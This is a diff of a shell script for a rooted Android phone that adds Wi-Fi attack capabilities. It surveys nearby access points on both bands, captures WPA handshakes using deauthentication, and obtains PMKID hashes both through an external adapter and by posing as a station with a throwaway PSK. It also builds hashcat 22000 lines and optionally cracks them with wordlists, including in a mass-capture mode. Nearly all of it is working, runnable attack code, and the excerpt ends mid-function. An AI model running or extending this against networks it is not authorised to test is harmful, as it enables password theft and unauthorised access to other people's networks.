@@ -123,7 +123,18 @@ android_wifi_reconnect() {
             # lease an IP but lag on installing the default route, leaving browsers/
             # Play with no path (traffic silently falls back to cellular). The route
             # being present is the real "apps can reach the internet" signal.
-            if ip route show table all 2>/dev/null | grep -i wlan0 | grep -qi default; then
+            #
+            # NOT `ip route show table all`: on this device that single call now
+            # costs 15-30s (confirmed by direct timing, reproducible in isolation,
+            # unrelated to this loop's own logic) -- it dumps every policy-routing
+            # table netd has created (one per UID range / per network), which has
+            # grown large over time. That one call alone accounted for the whole
+            # "mon-off takes 30s now" regression. `ip route get` asks the kernel to
+            # resolve a single concrete lookup through policy routing instead of
+            # dumping every table, so it stays fast regardless of how many tables
+            # exist, and it is a strictly more direct answer to "would traffic to
+            # the internet via wlan0 work right now" than grepping a raw dump.
+            if ip route get 1.1.1.1 oif wlan0 2>/dev/null | grep -q wlan0; then
                 return 0
             fi
             sleep 0.5; i=$((i + 1))
@@ -427,6 +438,12 @@ cmd_managed() {
     sleep 1
     # 2. Force con_mode solidly back to 0 (STA) with the interface down, retrying
     #    so a stuck transition can't leave the chip in monitor firing wake IRQs.
+    # NOTE (found 2026-12-25, not yet fixed): `ip link set wlan0 down` here can
+    # itself block ~30-40s on the STOCK qca_cld3_fig_v2 driver's own link-down
+    # handling -- confirmed NOT caused by rm12_mon_inject.ko (its own __exit path
+    # sleeps ~80ms total and has already run by this point). Vendor driver/
+    # firmware territory; not touched here given the prior wedged-radio incident
+    # from live driver poking (see BUILD_AND_RESEARCH_LOG). Flagging, not fixing.
     local tries=0
     while [ "$tries" -lt 4 ]; do
         ip link set wlan0 down >/dev/null 2>&1 || true
@@ -826,6 +843,32 @@ ensure_mon() {
     RM12_FORCE_REINIT=1 cmd_mon "$f" >/dev/null 2>&1
 }
 
+# Name of an external (non-wlan0) wlanN interface, if one is up -- wlan0 is
+# always the internal qca radio. Netlink-based (iw dev), not /sys/class/net,
+# so it works the same whether or not /sys happens to be bind-mounted into
+# the chroot: `iw`/`ip` talk to the kernel over netlink, which isn't gated by
+# the chroot's filesystem view at all. Bring one up first with
+# `rm12-usbwifi up` (mt76/ath9k/88XXau); this only detects, never loads it.
+ext_mon_iface() {
+    run_iw dev 2>/dev/null | awk '/^[[:space:]]*Interface wlan[1-9]/{print $2; exit}'
+}
+
+# Put an external adapter into monitor mode. Exactly the single command
+# docs/EXTERNAL_ADAPTERS.md documents as already proven safe across 5 swap
+# cycles on these adapters -- `iw dev wlanN set type monitor`, nothing else.
+# An earlier version of this also did an `ip link down`/`up` bracket around
+# that and a manual `iw ... set freq` afterward; neither belongs: hcxdumptool
+# tunes its own channel internally via its `-c` argument once it owns the
+# interface, so a pre-set freq is redundant, and the extra down/up bracket is
+# a deviation from the one command already known to be safe here -- drop both
+# rather than carry speculative extra steps on a USB/OTG path this device's
+# own docs flag as fragile. No channel argument needed; the caller's
+# hcxdumptool -c handles it. Best-effort: a failure here just means the
+# caller's hcxdumptool run comes up empty, same as any other miss.
+ensure_ext_mon() {   # iface
+    run_iw dev "$1" set type monitor >/dev/null 2>&1
+}
+
 # First crack wordlist present in the chroot (plain or .gz).
 default_wordlist() {
     local w
@@ -963,8 +1006,21 @@ cmd_crack() {
 }
 
 # All-channel airodump scan -> ranked rows: clients<TAB>ssid<TAB>bssid<TAB>ch<TAB>pwr
+#
+# Covers BOTH bands. Confirmed live (2026-12-25): a scan tuned onto 2.4GHz
+# (ensure_mon 6) never sees a 5GHz-only AP no matter how long it runs --
+# airodump's own channel hopper can only step within the band the radio is
+# CURRENTLY tuned to; on this stock qca_cld3_fig_v2, moving to a different
+# band requires the con_mode 0->4 reinit cycle (see cmd_mon/ensure_mon), which
+# only happens at the START of a scan, never mid-scan. So one single-band pass
+# structurally cannot find APs on the other band -- it isn't a weak-signal or
+# timing issue, the radio is never tuned there. Two passes, one per band,
+# fixes this; each gets half the requested duration so total wall time is
+# unchanged versus the old single-band scan.
 scan_aps() {
-    local dur="${1:-18}"
+    local dur="${1:-18}" half
+    half=$((dur / 2)); [ "$half" -lt 6 ] && half=6
+    # Pass 1: 2.4GHz (airodump hops channels 1-14 on its own from here).
     ensure_mon 6
     # -s INT: airodump-ng on this driver/build does not reliably exit on
     # plain SIGTERM. -k 5: even SIGINT was observed NOT reliably killing
@@ -973,7 +1029,14 @@ scan_aps() {
     # pcap-writing capture below, which SIGINT does kill cleanly. Rather
     # than chase that discrepancy further, force a SIGKILL 5s after the
     # deadline so this can never hang indefinitely regardless of cause.
-    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/scan-*; timeout -s INT -k 5 $dur airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan --update 2 >/dev/null 2>&1 || true"
+    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/scan-* $CHROOT_HS/scan5-*; timeout -s INT -k 5 $half airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan --update 2 >/dev/null 2>&1 || true"
+    # Pass 2: 5GHz (channel 36 start; airodump hops the rest of the UNII range).
+    ensure_mon 36
+    run_chroot "timeout -s INT -k 5 $half airodump-ng wlan0 --ignore-negative-one --output-format csv -w $CHROOT_HS/scan5 --update 2 >/dev/null 2>&1 || true"
+    # Merge: the awk parser below tolerates a repeated BSSID/Station header
+    # (it just re-enters the same section and keeps accumulating), so a plain
+    # concatenation of both CSVs into the one path it reads is sufficient.
+    run_chroot "cat $CHROOT_HS/scan5-01.csv >> $CHROOT_HS/scan-01.csv 2>/dev/null || true"
     [ -f "$SCAN_CSV" ] || return 0
     awk -F, '
         function trim(s){gsub(/^[ \r]+|[ \r]+$/,"",s);return s}
@@ -1075,6 +1138,14 @@ validate_hs() {   # capfile(chroot) bssid essid [verbose]
     return 1
 }
 
+# What kind of usable material does this cap hold for the target bssid?
+# Echoes 'pmkid' (22000 type 01) or 'eapol' (crackable M-pair, type 02), empty
+# if neither. Used only to LABEL/save correctly -- validate_hs is the gate.
+hs_kind() {   # capfile(chroot) bssid
+    local tb; tb=$(echo "$2" | tr -d ':' | tr 'ABCDEF' 'abcdef')
+    run_chroot "T=\$(mktemp 2>/dev/null || echo /root/rm12hs/.rm12k.22000); hcxpcapngtool -o \$T '$1' >/dev/null 2>&1; awk -F'*' -v b='$tb' 'tolower(\$4)==b && \$1==\"WPA\"{if(\$2==\"01\"){print \"pmkid\";found=1;exit} else kind=\"eapol\"} END{if(!found && kind)print kind}' \$T 2>/dev/null; rm -f \$T"
+}
+
 # wifite-style multi-tool analysis printout for one target.
 analyze_hs() {   # capfile(chroot) bssid essid
     local cap="$1" bssid="$2" essid="$3"
@@ -1098,7 +1169,7 @@ analyze_hs() {   # capfile(chroot) bssid essid
 # Capture one AP's handshake: airodump locked + spaced deauth, validate-in-loop,
 # validate-before-save (wifite), then analyze + crack.
 capture_hs() {   # bssid channel essid [wordlist]
-    local bssid="$1" ch="$2" essid="$3" wl="$4" clients out nm
+    local bssid="$1" ch="$2" essid="$3" wl="$4" clients out nm kind
     clients="$(clients_of "$bssid")"
     echo ""
     echo "[*] Target: ${essid:-<hidden>}  $bssid  ch$ch"
@@ -1111,41 +1182,79 @@ capture_hs() {   # bssid channel essid [wordlist]
     else
         echo "[*] Clients: none found"
     fi
-    ensure_mon "$ch"
     local tb; tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
 
     # PMKID-first: no deauth, no client required at all, immune to a kicked-off
     # client roaming to a different saved network instead of rejoining this one
     # (the actual failure mode the deauth-only path hits in practice). Short,
     # bounded, non-destructive; falls through to the deauth loop below on a miss.
-    echo "[*] Trying PMKID capture first (no deauth, no client needed, ~18s)..."
+    #
+    # Internal wlan0 can't do hcxdumptool's *active, client-less* PMKID request,
+    # but it CAN still capture a PMKID (see below). hcxdumptool 7.x (nl80211)
+    # needs a lone monitor interface on the wiphy and arms the monitor vdev
+    # itself. On stock qca_cld3_fig_v2 (GKI 6.18) that is impossible: `iw dev
+    # wlan0 set type monitor` returns -95 (EOPNOTSUPP), so a real nl80211 monitor
+    # can't be made, and pointing hcxdumptool at the con_mode=4 monitor vdev hangs
+    # the firmware -> SSR (verified live 2026-12-25; see memory
+    # rm12-internal-hcxdumptool-driver-limit). This is NOT the old "-EINVAL
+    # down/up bounce" theory, and NOT a version gap -- the OP6T runs the identical
+    # hcxdumptool 7.1.2; it works there only because its older qcacld-3.0 lets
+    # airmon-ng leave a lone monitor iface. scripts/hcxdumptool hard-blocks
+    # hcxdumptool on wlan0 for this reason.
+    #
+    # PMKID itself still lands internally: it rides in EAPOL-M1, so the
+    # deauth/airodump fallback below captures it whenever a client reassociates
+    # (its confirm() / validate_hs already accept a PMKID and flag it). Only the
+    # no-client-needed solicitation is external-only. An external USB adapter
+    # (mt76/ath9k/88XXau via rm12-usbwifi) has no such limit -- its monitor set is
+    # a plain down/type/up/freq -- so route the client-less PMKID through one when
+    # it's up, and fall through to the internal deauth path otherwise.
     # hcxdumptool's own docs: its -c channel arg REQUIRES a band letter suffix
     # ("mandatory to add band information") or it silently falls back to
-    # hopping its own default channel set instead of locking to ours. It also
-    # explicitly warns it changes the interface's mode and virtual MAC as part
-    # of its own operation -- so re-run ensure_mon unconditionally afterward
-    # rather than assume it left wlan0 the way capture_hs expects.
+    # hopping its own default channel set instead of locking to ours.
     hcxband="a"; [ "$ch" -ge 36 ] 2>/dev/null && hcxband="b"
-    run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/pmkid-01.pcapng;
-        timeout 18 hcxdumptool -i wlan0 -c ${ch}${hcxband} -w $CHROOT_HS/pmkid-01.pcapng -t 15 --rds=0 >/dev/null 2>&1"
-    ensure_mon "$ch"
-    if validate_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid" verbose; then
-        mkdir -p "$SDCARD_CAP" 2>/dev/null
-        nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
-        out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S)_pmkid.cap"
-        cp "${HOSTPFX}$CHROOT_HS/pmkid-01.pcapng" "$out" 2>/dev/null
-        echo "[OK] PMKID captured with zero deauth -> $out $SDCARD_CAP_NOTE"
-        analyze_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid"
-        if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
-            [ -z "$wl" ] && wl="$(get_wordlist)"
-            if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
-            else echo "[i] auto-crack on, but no wordlist set (rm12-wifi wordlist)."; fi
-        else
-            echo "[i] Not cracking (auto-crack off). Crack it: rm12 -> [k], or 'rm12-wifi crack'."
+    ext_iface="$(ext_mon_iface)"
+    if [ -n "$ext_iface" ]; then
+        echo "[*] Trying PMKID capture first via external adapter $ext_iface (no deauth, no client needed, ~18s)..."
+        ensure_ext_mon "$ext_iface"
+        run_chroot "mkdir -p $CHROOT_HS; rm -f $CHROOT_HS/pmkid-01.pcapng;
+            timeout 18 hcxdumptool -i $ext_iface -c ${ch}${hcxband} -w $CHROOT_HS/pmkid-01.pcapng -t 15 --rds=0 >/dev/null 2>&1"
+        # wlan0 was never touched by this -- no ensure_mon reinit needed.
+        if validate_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid" verbose; then
+            mkdir -p "$SDCARD_CAP" 2>/dev/null
+            nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
+            out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S)_pmkid.cap"
+            cp "${HOSTPFX}$CHROOT_HS/pmkid-01.pcapng" "$out" 2>/dev/null
+            echo "[OK] PMKID captured with zero deauth (via $ext_iface) -> $out $SDCARD_CAP_NOTE"
+            analyze_hs "$CHROOT_HS/pmkid-01.pcapng" "$bssid" "$essid"
+            if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
+                [ -z "$wl" ] && wl="$(get_wordlist)"
+                if [ -n "$wl" ]; then crack_bg "$bssid" "$out" "$wl" "$nm"
+                else echo "[i] auto-crack on, but no wordlist set (rm12-wifi wordlist)."; fi
+            else
+                echo "[i] Not cracking (auto-crack off). Crack it: rm12 -> [k], or 'rm12-wifi crack'."
+            fi
+            return 0
         fi
-        return 0
+        echo "[i] No PMKID on first try -- falling back to deauth-based capture."
+    else
+        echo "[i] No external adapter -- skipping the CLIENT-LESS PMKID attempt (internal wlan0 can't run hcxdumptool: driver rejects nl80211 monitor; plug in an RTL8812AU/AR9271/MT7612U + 'rm12-usbwifi up' for that). Internal still grabs the PMKID from M1 when a client reassociates -- going to the deauth/airodump capture."
     fi
-    echo "[i] No PMKID on first try -- falling back to deauth-based capture."
+    # Established project convention (docs/offsec playbook, mon-on/mon-off):
+    # NEVER touch wlan0 by default -- it's what Wi-Fi-ADB rides on during any
+    # external-adapter test. Internal-radio use (this deauth/airodump fallback)
+    # is opt-in only, same as mon-on's bare-vs-"--internal" split. Set
+    # RM12_EXT_ONLY=1 to enforce that here too: stop cleanly instead of ever
+    # reaching ensure_mon, no matter how the external attempt above went.
+    if [ "${RM12_EXT_ONLY:-0}" = "1" ]; then
+        echo "[i] RM12_EXT_ONLY=1 -- stopping here, wlan0 will not be touched."
+        return 1
+    fi
+    # wlan0 only needs to come up in monitor mode for THIS, the deauth/airodump
+    # fallback -- do it here, not at the top of the function, so a successful
+    # external-adapter PMKID capture above (which already `return 0`s) never
+    # touches wlan0 or the managed-mode Wi-Fi connection riding on it at all.
+    ensure_mon "$ch"
     echo "[*] Capturing (locked airodump + spaced deauth; stops the instant a usable handshake is confirmed, ~115s max)..."
     # The in-loop gate is the AUTHORITATIVE validator: aircrack's cheap "1 handshake"
     # pre-check, then hcxpcapngtool must emit a crackable EAPOL pair/PMKID for THIS
@@ -1187,11 +1296,19 @@ capture_hs() {   # bssid channel essid [wordlist]
     # Re-validate android-side before saving (defensive; the loop already confirmed).
     if validate_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid" verbose; then
         mkdir -p "$SDCARD_CAP" 2>/dev/null
+        kind=$(hs_kind "$CHROOT_HS/hs-01.cap" "$bssid")
         nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
-        out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).cap"
-        run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
-        cp "${HOSTPFX}$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "${HOSTPFX}$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
-        echo "[OK] Saved -> $out $SDCARD_CAP_NOTE"
+        out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S)${kind:+_$kind}.cap"
+        if [ "$kind" = "pmkid" ]; then
+            # Save the RAW cap: wpaclean keeps only full 4-way frames and would
+            # strip a PMKID-only capture, destroying the hash.
+            cp "${HOSTPFX}$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
+            echo "[OK] PMKID captured (internal wlan0, from M1 on reassoc) -> $out $SDCARD_CAP_NOTE"
+        else
+            run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
+            cp "${HOSTPFX}$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "${HOSTPFX}$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
+            echo "[OK] Saved handshake -> $out $SDCARD_CAP_NOTE"
+        fi
         analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
         # Cracking is OPT-IN. By default we save & stop; the human cracks it when
         # they choose, from the menu (rm12 -> [k]) or `rm12-wifi crack`. Auto-crack
@@ -1292,7 +1409,7 @@ parse_selection() {
 cmd_scan_aps() {
     echo "[*] Scanning all channels for APs (~30s, monitor mode)..."
     scan_aps 30 > "$APS_TMP"
-    cmd_managed >/dev/null 2>&1
+    restore_if_touched
     local cnt; cnt=$(grep -c . "$APS_TMP" 2>/dev/null)
     [ "${cnt:-0}" -eq 0 ] 2>/dev/null && { echo "[!] No APs found (Wi-Fi quiet or monitor failed)."; return 1; }
     echo ""; print_ap_table; echo ""
@@ -1326,25 +1443,101 @@ cmd_hs_check() {   # capfile [bssid] [essid]
     validate_hs "$cc" "$bssid" "$essid" verbose
 }
 
+# Resolve <ssid|bssid> to bssid<TAB>channel<TAB>ssid via Android's OWN Wi-Fi scan
+# cache -- the same data Stryker's own AP list is built from. It naturally covers
+# BOTH bands because the real STA radio scans both as part of a normal Wi-Fi
+# scan; our own monitor-mode survey (scan_aps) cannot reach 5GHz on this FullMAC
+# driver (confirmed live: airodump's channel-hopper silently can't move the vdev
+# there). Tried FIRST in cmd_handshake, before monitor mode is ever entered --
+# a hit here needs no con_mode cycle at all to locate, so it is also faster than
+# the old survey-only path whenever the target was seen recently. Not available
+# from inside the Kali chroot (no Android netstack visible there); scan_aps is
+# the only option in that context.
+android_scan_lookup() {
+    local target="$1" out
+    is_chroot && return 1
+    run_android_cmd wifi start-scan >/dev/null 2>&1 || true
+    sleep 4
+    out=$(run_android_cmd wifi list-scan-results 2>/dev/null | awk -v t="$target" '
+        BEGIN { want_bssid = (tolower(t) ~ /^([0-9a-f]{2}:){5}[0-9a-f]{2}$/) }
+        NR > 1 && NF >= 5 && $1 ~ /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/ {
+            bssid=$1; freq=$2+0
+            ssid=""
+            for (i=5; i<=NF; i++) { if ($i ~ /^\[/) break; ssid = (ssid=="" ? $i : ssid " " $i) }
+            if (want_bssid) { ok = (tolower(bssid)==tolower(t)) } else { ok = (tolower(ssid)==tolower(t)) }
+            if (ok) {
+                if (freq==2484) ch=14
+                else if (freq>=2412 && freq<=2472) ch=int((freq-2407)/5)
+                else if (freq>=5000) ch=int((freq-5000)/5)
+                else ch=0
+                if (ch>0) { printf "%s\t%s\t%s\n", bssid, ch, ssid; exit }
+            }
+        }
+    ')
+    [ -n "$out" ] || return 1
+    echo "$out"
+}
+
+# cmd_managed does a full wlan0 radio reset (ip link down, con_mode cycle,
+# android_wifi_set disabled/enabled) -- exactly the kind of bounce that kills
+# a Wi-Fi-ADB connection riding on wlan0. cmd_handshake used to call it
+# unconditionally after every capture_hs, even a successful external-adapter
+# PMKID capture that never touched wlan0 at all (capture_hs only calls
+# ensure_mon on the deauth fallback path now). Check con_mode first: if it's
+# still 0, wlan0 was never disturbed and there's nothing to restore.
+restore_if_touched() {
+    [ "$(cat "$CON_NODE" 2>/dev/null)" = "0" ] && return 0
+    cmd_managed >/dev/null 2>&1
+}
+
 cmd_handshake() {
-    local target="$1" wl="$2" line sel idxs n i cnt
+    local target="$1" arg2="$2" arg3="$3" wl ch_override line sel idxs n i cnt aline
+    # arg2 is a channel override if purely numeric (1-177), else it's the wordlist
+    # (keeps the old `handshake <ssid> [wordlist]` form working unchanged).
+    case "$arg2" in
+        '') : ;;
+        *[!0-9]*) wl="$arg2" ;;
+        *) ch_override="$arg2"; wl="$arg3" ;;
+    esac
+    if [ -n "$ch_override" ]; then
+        case "$target" in
+            *:*:*:*:*:*) : ;;
+            *) echo "[!] An explicit channel needs a BSSID target, not an SSID name."; return 1 ;;
+        esac
+        # Bypasses scan_aps's locate-by-survey step entirely. Needed for a 5GHz
+        # AP: scan_aps's own multi-channel survey cannot currently reach 5GHz on
+        # this FullMAC driver (airodump's channel-hopper silently can't move the
+        # vdev there -- confirmed live), but a known channel + ensure_mon's
+        # con_mode-cycle retune + capture_hs's own channel-locked hcxdumptool/
+        # airodump invocation (`-c $ch`, no hopping) works regardless of band.
+        echo "[*] Explicit channel $ch_override for $target (skipping locate-scan)."
+        capture_hs "$target" "$ch_override" "" "$wl"
+        restore_if_touched; return
+    fi
     if [ -n "$target" ] && [ "$target" != "all" ]; then
+        aline=$(android_scan_lookup "$target")
+        if [ -n "$aline" ]; then
+            echo "[*] Found '$target' via Android's own scan cache (both bands; no monitor-mode survey needed to locate)."
+            capture_hs "$(echo "$aline" | cut -f1)" "$(echo "$aline" | cut -f2)" "$(echo "$aline" | cut -f3)" "$wl"
+            restore_if_touched; return
+        fi
+        echo "[*] Not in Android's scan cache; falling back to our own monitor-mode survey..."
         echo "[*] Scanning to locate '$target'..."
         scan_aps 15 > "$APS_TMP"
         case "$target" in
             *:*:*:*:*:*) line=$(grep -i "$target" "$APS_TMP" | head -1) ;;
             *)           line=$(awk -F'\t' -v s="$target" 'tolower($2)==tolower(s){print;exit}' "$APS_TMP") ;;
         esac
-        [ -z "$line" ] && { echo "[!] '$target' not found in scan."; cmd_managed >/dev/null 2>&1; return 1; }
+        [ -z "$line" ] && { echo "[!] '$target' not found in scan."; restore_if_touched; return 1; }
         capture_hs "$(echo "$line" | cut -f3)" "$(echo "$line" | cut -f4)" "$(echo "$line" | cut -f2)" "$wl"
-        cmd_managed >/dev/null 2>&1; return
+        restore_if_touched; return
     fi
-    if [ "$target" = "all" ]; then capture_all "$wl"; cmd_managed >/dev/null 2>&1; return; fi
+    if [ "$target" = "all" ]; then capture_all "$wl"; restore_if_touched; return; fi
 
     echo "[*] Scanning all channels for APs (~30s)..."
     scan_aps 30 > "$APS_TMP"
     local cnt; cnt=$(grep -c . "$APS_TMP" 2>/dev/null)
-    [ "${cnt:-0}" -eq 0 ] 2>/dev/null && { echo "[!] No APs found."; cmd_managed >/dev/null 2>&1; return 1; }
+    [ "${cnt:-0}" -eq 0 ] 2>/dev/null && { echo "[!] No APs found."; restore_if_touched; return 1; }
     echo ""; print_ap_table; echo ""
     printf "\033[32m[+]\033[0m select target(s)  (e.g. 1 · 1,3,5 · 2-4),  'all' for mass capture,  'q' to quit: "
     read sel
@@ -1364,7 +1557,212 @@ cmd_handshake() {
                done
            fi ;;
     esac
-    cmd_managed >/dev/null 2>&1
+    restore_if_touched
+}
+
+# --- Client-less PMKID via STA-solicitation (internal radio, managed mode) ----
+# PROVEN 2026-12-25: stock qca_cld3_fig_v2 can't run hcxdumptool's active,
+# client-less PMKID request (no nl80211 monitor -- see capture_hs), BUT the
+# radio can still obtain a PMKID a different way: by BEING the station.
+# wpa_supplicant associates to the AP with a throwaway PSK; the AP sends
+# EAPOL-M1 carrying the RSN PMKID *before* the PSK is ever verified, so the
+# association failing afterward is irrelevant -- the PMKID is already in the -dd
+# debug log. No monitor, no deauth, no client needed, no firmware risk (plain
+# managed STA, con_mode stays 0). Only APs that actually emit a PMKID yield one;
+# whether a PMKID comes back is a property of the AP, not of this radio (some
+# APs never emit one, to any client, by any method).
+#
+# A managed-mode tcpdump of wlan0 is Ethernet-DLT (no 802.11 frames), so
+# hcxpcapngtool can't extract the PMKID from it -- verified dead. Instead we
+# parse the debug log deterministically and reconstruct the hashcat 22000 line:
+#   WPA*01*<pmkid>*<apmac>*<stamac>*<essid-hex>***01
+# 9 fields; 7 and 8 empty, field 9 = messagepair 01. Verified-valid against a
+# known-good hcxpcapngtool line and confirmed to parse+run in hashcat -m 22000.
+cmd_pmkid() {   # ssid|bssid [wordlist]
+    local target="$1" wl="$2" aline line bssid ch essid essidhex conf log tb pmkid stamac nm out hline
+    [ -z "$target" ] && { echo "usage: rm12-wifi pmkid <ssid|bssid> [wordlist]"; return 1; }
+    # Runs in either world: from the Android root shell (frees wlan0 via svc +
+    # cmd wifi) or inside the chroot (cmd wifi only -- this is how the wifite
+    # wrapper drives it). android_wifi_set already abstracts that difference.
+    # The real ESSID is REQUIRED (it is the PBKDF2 salt, so without it the saved
+    # PMKID hash is uncrackable). A caller that already knows the target passes
+    # it explicitly via RM12_PMKID_ESSID (+ optional RM12_PMKID_CH) so no scan is
+    # needed -- the only way to resolve a target from inside the chroot, where
+    # Android's scan cache isn't visible.
+    if [ -n "$RM12_PMKID_ESSID" ] && printf '%s' "$target" | grep -qiE '^([0-9a-f]{2}:){5}[0-9a-f]{2}$'; then
+        bssid="$target"; essid="$RM12_PMKID_ESSID"; ch="${RM12_PMKID_CH:-?}"
+        echo "[*] Target (explicit): $essid  $bssid  ch$ch"
+    else
+        aline=$(android_scan_lookup "$target")
+        if [ -n "$aline" ]; then
+            bssid=$(echo "$aline" | cut -f1); ch=$(echo "$aline" | cut -f2); essid=$(echo "$aline" | cut -f3)
+            echo "[*] Target via Android scan cache: ${essid:-<hidden>}  $bssid  ch$ch"
+        elif is_chroot; then
+            echo "[!] In the chroot I can't read Android's scan cache. Pass the ESSID explicitly:"
+            echo "    RM12_PMKID_ESSID='<name>' rm12-wifi pmkid <bssid>"
+            echo "    (or run 'rm12-wifi pmkid <name>' from the Android root shell, which can scan)"
+            return 1
+        else
+            echo "[*] Not in Android scan cache; monitor-mode survey to locate '$target'..."
+            scan_aps 15 > "$APS_TMP"
+            case "$target" in
+                *:*:*:*:*:*) line=$(grep -i "$target" "$APS_TMP" | head -1) ;;
+                *)           line=$(awk -F'\t' -v s="$target" 'tolower($2)==tolower(s){print;exit}' "$APS_TMP") ;;
+            esac
+            [ -z "$line" ] && { echo "[!] '$target' not found."; restore_if_touched; return 1; }
+            essid=$(echo "$line" | cut -f2); bssid=$(echo "$line" | cut -f3); ch=$(echo "$line" | cut -f4)
+            echo "[*] Target via survey: ${essid:-<hidden>}  $bssid  ch$ch"
+        fi
+    fi
+    [ -z "$bssid" ] && { echo "[!] Could not resolve a BSSID for '$target'."; return 1; }
+    [ -z "$essid" ] && { echo "[!] Resolved $bssid but no ESSID -- can't build a crackable PMKID hash without it (PBKDF2 salt). Aborting."; return 1; }
+    tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
+    essidhex=$(printf '%s' "$essid" | od -A n -t x1 -v | tr -d ' \n')
+    conf="${HOSTPFX}/root/rm12hs/wpa_pmkid.conf"
+    log="${HOSTPFX}/root/rm12hs/wpa_pmkid.log"
+    run_chroot "mkdir -p /root/rm12hs" >/dev/null 2>&1
+    # Throwaway PSK on purpose: association fails right after M1, which is all we need.
+    cat > "$conf" <<CFG
+ctrl_interface=/root/rm12hs/wpa_pmkid_ctrl
+network={
+    ssid="$essid"
+    bssid=$bssid
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    psk="solicitpmkid0"
+}
+CFG
+    echo "[*] Soliciting PMKID from $bssid as a station (managed mode, throwaway PSK, ~22s)..."
+    echo "[*] (no monitor, no deauth -- the AP sends the PMKID in M1 before the PSK is checked)"
+    # Restore Wi-Fi if interrupted mid-solicit.
+    trap 'android_wifi_set enabled >/dev/null 2>&1' INT TERM
+    # Free wlan0 from Android's own supplicant so ours can own it.
+    android_wifi_set disabled; sleep 3
+    ip link set wlan0 up >/dev/null 2>&1; wait_for_operstate up 20 >/dev/null 2>&1
+    rm -f "$log" 2>/dev/null
+    run_chroot "wpa_supplicant -dd -i wlan0 -Dnl80211 -c /root/rm12hs/wpa_pmkid.conf > /root/rm12hs/wpa_pmkid.log 2>&1 &
+        WS=\$!; sleep 22; kill \$WS 2>/dev/null; sleep 1; kill -9 \$WS 2>/dev/null; true"
+    # Belt-and-suspenders: kill any lingering solicit supplicant by its CONF name
+    # ONLY -- never a blanket `pkill wpa_supplicant`, which would also kill
+    # Android's own system supplicant and drop Wi-Fi for the whole phone.
+    for p in $(ps -ef 2>/dev/null | grep 'wpa_pmkid.conf' | grep -v grep | awk '{print $2}'); do kill "$p" 2>/dev/null; done
+    trap - INT TERM
+    # Restore Android Wi-Fi (con_mode never changed, so no radio reset needed --
+    # just hand wlan0 back). From the Android shell, do a full reconnect so apps
+    # get their route back; inside the chroot there's no Android netstack to wait
+    # on (and the wifite wrapper is about to take the radio into monitor anyway),
+    # so just re-enable and return.
+    if is_chroot; then
+        android_wifi_set enabled >/dev/null 2>&1
+    else
+        android_wifi_reconnect >/dev/null 2>&1 || android_wifi_set enabled >/dev/null 2>&1
+    fi
+    # Parse the debug log: last PMKID seen + our own (possibly randomized) STA MAC.
+    pmkid=$(grep -i 'PMKID from Authenticator' "$log" 2>/dev/null | tail -1 | sed 's/.*hexdump(len=16)://' | tr -d ' \r\n')
+    stamac=$(grep -i 'Own MAC address' "$log" 2>/dev/null | tail -1 | sed 's/.*Own MAC address: *//' | tr -d ': \r\n')
+    if [ -z "$pmkid" ] || [ "${#pmkid}" -ne 32 ]; then
+        echo "[!] No PMKID received from $bssid."
+        if grep -qi 'Associated with' "$log" 2>/dev/null; then
+            echo "    (Associated OK, but the AP's M1 carried no RSN PMKID -- this AP simply doesn't do PMKID. Use 'rm12-wifi handshake' for a 4-way handshake instead.)"
+        else
+            echo "    (Never associated -- AP out of range, wrong band, or 802.11w/assoc refused. Try 'rm12-wifi handshake $target'.)"
+        fi
+        return 1
+    fi
+    [ -z "$stamac" ] && stamac=$(ip link show wlan0 2>/dev/null | awk '/link\/ether/{print $2}' | tr -d ':')
+    # Build the verified 22000 PMKID line and save it.
+    mkdir -p "$SDCARD_CAP" 2>/dev/null
+    nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
+    out="$SDCARD_CAP/pmkid_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).22000"
